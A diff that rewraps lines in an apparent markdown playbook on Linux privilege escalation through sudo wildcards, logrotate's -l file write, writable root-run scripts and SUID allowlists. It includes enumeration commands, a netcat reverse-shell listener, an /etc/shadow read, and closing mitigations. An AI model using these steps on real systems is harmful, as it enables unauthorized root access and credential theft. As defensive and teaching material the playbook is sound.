@@ -1,22 +1,31 @@
 # Linux Sudo and Service Misconfiguration Local Privilege Escalation
 
-Service accounts w/ limited sudo access → escalation via: dangerous-flag primitives in sudo-allowed binaries (arb file write), user-owned/group-writable scripts executed as root, SUID helpers allowlisting file manipulation commands, crontab overwrite on writable partitions.
+Service accounts w/ limited sudo access → escalation via: dangerous-flag
+primitives in sudo-allowed binaries (arb file write), user-owned/group-writable
+scripts executed as root, SUID helpers allowlisting file manipulation commands,
+crontab overwrite on writable partitions.
 
 ## Indicators
 
-- `sudo -l` / `sudo -n --list` shows NOPASSWD entries for service management scripts, log helpers, logrotate, other utilities w/ wildcard args
-- Sudo-invocable scripts writable by invoking user/group (`find /opt /usr/local -name "*.sh" -writable 2>/dev/null`)
+- `sudo -l` / `sudo -n --list` shows NOPASSWD entries for service management
+  scripts, log helpers, logrotate, other utilities w/ wildcard args
+- Sudo-invocable scripts writable by invoking user/group (`find /opt /usr/local
+  -name "*.sh" -writable 2>/dev/null`)
 - Scripts invoking `chown -R` on user-supplied path w/o validation
-- Group-writable wrapper scripts (`find /usr/lib/ /opt/ -type f -perm -g=w -ls 2>/dev/null`)
+- Group-writable wrapper scripts (`find /usr/lib/ /opt/ -type f -perm -g=w -ls
+  2>/dev/null`)
 - Custom SUID binaries allowlisting `cp`, `mv`, `echo`, `chmod`, `chown`
-- Systemd service files referencing writable scripts (`grep -r 'ExecStart' /etc/systemd/system/ | grep '\.sh'`)
+- Systemd service files referencing writable scripts (`grep -r 'ExecStart'
+  /etc/systemd/system/ | grep '\.sh'`)
 - Read-only squashfs root w/ writable `/var/` or `/tmp/` containing cron files
 
 ---
 
 ## Variant 1: logrotate sudo — `-l` Flag Arbitrary File Write
 
-`logrotate -l <file>` writes log output (incl. error messages) to specified file. `NOPASSWD: /usr/sbin/logrotate *` = arb file write as root; attacker-controlled config argument appears verbatim in output as error message.
+`logrotate -l <file>` writes log output (incl. error messages) to specified
+file. `NOPASSWD: /usr/sbin/logrotate *` = arb file write as root;
+attacker-controlled config argument appears verbatim in output as error message.
 
 ```bash
 sudo -l | grep logrotate  # Look for: NOPASSWD: /usr/sbin/logrotate *
@@ -67,7 +76,10 @@ sudo /usr/local/<app>/scripts/certproxyService.sh restart
 
 ## Variant 3: Custom SUID Binary Allowlist Abuse — Crontab Overwrite
 
-Embedded appliances ship custom SUID binary as restricted sudo implementation; executes hardcoded allowlist via `execv`. Allowlisted `cp`/`mv`/`echo` sufficient for escalation. On read-only squashfs root, crontab lives on writable partition (`/var/`).
+Embedded appliances ship custom SUID binary as restricted sudo implementation;
+executes hardcoded allowlist via `execv`. Allowlisted `cp`/`mv`/`echo`
+sufficient for escalation. On read-only squashfs root, crontab lives on writable
+partition (`/var/`).
 
 ```bash
 find / -perm -4000 -type f 2>/dev/null | grep -v -E '(^/usr/bin/sudo$|^/usr/bin/passwd$)'
@@ -96,7 +108,8 @@ nc -lvnp 1270  # wait up to 60s for cron
 
 ## Variant 4: Group-Writable Shared Service Wrapper Script
 
-Single wrapper script used as entry point for many services, all launched as root via symlinks. Group-write permissions → any group member injects commands.
+Single wrapper script used as entry point for many services, all launched as
+root via symlinks. Group-write permissions → any group member injects commands.
 
 ```bash
 ls -la /usr/lib/vmware-vmon/java-wrapper-vmon
@@ -135,8 +148,16 @@ cat /etc/shadow | head -5
 
 ## Key Takeaways
 
-- Wildcard sudo entries dangerous: `NOPASSWD: /usr/sbin/logrotate *` = arb file write via `-l` flag; review any utility w/ side effects before granting w/ wildcard args
-- `chown -R` on user-supplied paths = escalation primitive; recursive ownership change of privileged scripts → two-step chain
-- Group-writable root-executed scripts = equivalent to SUID: every group member has write access to root execution context
-- SUID allowlists w/ `cp`/`echo`/`mv` enable arb file write even on read-only embedded firmware via writable partitions
-- Mitigations: restrict sudo to specific non-dangerous commands w/ allowlisted fixed args; ensure sudo-invocable scripts root-owned + not group-writable; avoid `chown -R` on user-supplied paths; restrict SUID allowlists to read-only commands on appliances
+- Wildcard sudo entries dangerous: `NOPASSWD: /usr/sbin/logrotate *` = arb file
+  write via `-l` flag; review any utility w/ side effects before granting w/
+  wildcard args
+- `chown -R` on user-supplied paths = escalation primitive; recursive ownership
+  change of privileged scripts → two-step chain
+- Group-writable root-executed scripts = equivalent to SUID: every group member
+  has write access to root execution context
+- SUID allowlists w/ `cp`/`echo`/`mv` enable arb file write even on read-only
+  embedded firmware via writable partitions
+- Mitigations: restrict sudo to specific non-dangerous commands w/ allowlisted
+  fixed args; ensure sudo-invocable scripts root-owned + not group-writable;
+  avoid `chown -R` on user-supplied paths; restrict SUID allowlists to read-only
+  commands on appliances
